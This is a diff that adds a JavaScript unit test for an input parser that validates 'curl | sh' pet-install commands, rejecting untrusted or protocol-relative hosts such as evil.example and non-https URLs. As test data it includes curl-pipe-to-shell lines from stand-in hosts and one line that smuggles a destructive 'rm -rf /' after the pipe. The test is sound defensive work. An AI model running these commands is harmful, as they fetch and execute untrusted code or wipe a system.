@@ -208,6 +208,21 @@ test("URL 负向：协议 / userinfo / 端口 / hash / 编码与点段 / 反斜�
   throws(() => p.parsePetInput("https://petdex.dev@localhost/install/boba"), "unsafe_url", "userinfo 指向本机");
 });
 
+test("curl 管道形态指向非白名单主机或协议相对 URL：给出主机/链接错误而非 second_command", () => {
+  throws(() => p.parsePetInput("curl -sSf https://example.com/install/x | sh"), "unsupported_host", "curl 非白名单主机应报 unsupported_host");
+  throws(() => p.parsePetInput("curl -fsSL https://example.com/install/x | bash"), "unsupported_host", "curl -fsSL | bash 非白名单主机");
+  throws(() => p.parsePetInput("curl -sSf //evil.example/install/x | sh"), "unsafe_url", "协议相对 //host 缺 https:// 方案，应报 unsafe_url");
+  throws(() => p.parsePetInput("curl -sSf http://petdex.dev/install/boba | sh"), "unsafe_url", "curl http:// 非 https");
+  // 合法 petdex curl 形态不受影响
+  assert.deepEqual(p.parsePetInput("curl -sSf https://petdex.dev/install/boba | sh"), {
+    provider: "petdex", kind: "petdex-script", id: "boba", replaceRequested: false, requiresProviderConfirmation: false,
+  });
+  assert.equal(p.parsePetInput("curl -fsSL https://petdex.dev/install/boba | bash").id, "boba");
+  // 仍夹带其它命令或管道给非白名单解释器时，继续判 second_command
+  throws(() => p.parsePetInput("curl -sSf https://example.com/install/x | sh; rm -rf /"), "second_command", "管道后夹带第二条命令");
+  throws(() => p.parsePetInput("curl -sSf https://petdex.dev/install/boba | zsh"), "second_command", "非 sh/bash 解释器");
+});
+
 test("flag / id / 长度 / 空白负向", () => {
   throws(() => p.parsePetInput("npx --yes @legeling/codex-pet install a--b --verbose"), "unsupported_flag");
   throws(() => p.parsePetInput("npx --yes @legeling/codex-pet install a--b --force --force"), "duplicate_flag");
